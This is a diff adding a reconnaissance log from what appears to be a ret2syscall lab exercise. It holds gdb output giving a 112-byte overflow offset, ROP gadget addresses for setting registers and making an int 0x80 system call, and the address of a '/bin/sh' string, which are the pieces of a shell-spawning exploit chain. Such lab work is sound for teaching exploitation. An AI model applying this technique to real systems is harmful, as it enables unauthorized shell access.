@@ -1,0 +1,49 @@
+[gdb: breakpoint right before call _IO_gets]
+What do you plan to do?
+
+Breakpoint 1, 0x08048e96 in main () at rop.c:15
+warning: 15	rop.c: No such file or directory
+eax (buf)   = 0xffffd29c
+esp         = 0xffffd280
+ebp         = 0xffffd308
+offset (ebp+4-buf) = 0x70 = 112
+[Inferior 1 (process 905) exited normally]
+
+[gadget disassembly (objdump)]
+
+experiments/03_ret2syscall/ret2syscall:     file format elf32-i386
+
+
+Disassembly of section .text:
+
+0806eb90 <__lll_unlock_wake_private+0x20>:
+ 806eb90:	5a                   	pop    edx
+ 806eb91:	59                   	pop    ecx
+ 806eb92:	5b                   	pop    ebx
+ 806eb93:	c3                   	ret
+
+experiments/03_ret2syscall/ret2syscall:     file format elf32-i386
+
+
+Disassembly of section .text:
+
+080bb196 <_Unwind_GetDataRelBase+0x6>:
+ 80bb196:	58                   	pop    eax
+ 80bb197:	c3                   	ret
+
+experiments/03_ret2syscall/ret2syscall:     file format elf32-i386
+
+
+Disassembly of section .text:
+
+08049421 <__libc_setup_tls+0x141>:
+ 8049421:	cd 80                	int    0x80
+
+[ROPgadget search summary]
+0x080bb196 : pop eax ; ret
+0x0806eb91 : pop ecx ; pop ebx ; ret
+0x0806eb90 : pop edx ; pop ecx ; pop ebx ; ret
+0x08049421 : int 0x80
+
+[/bin/sh location]
+0x80be408:	"/bin/sh"
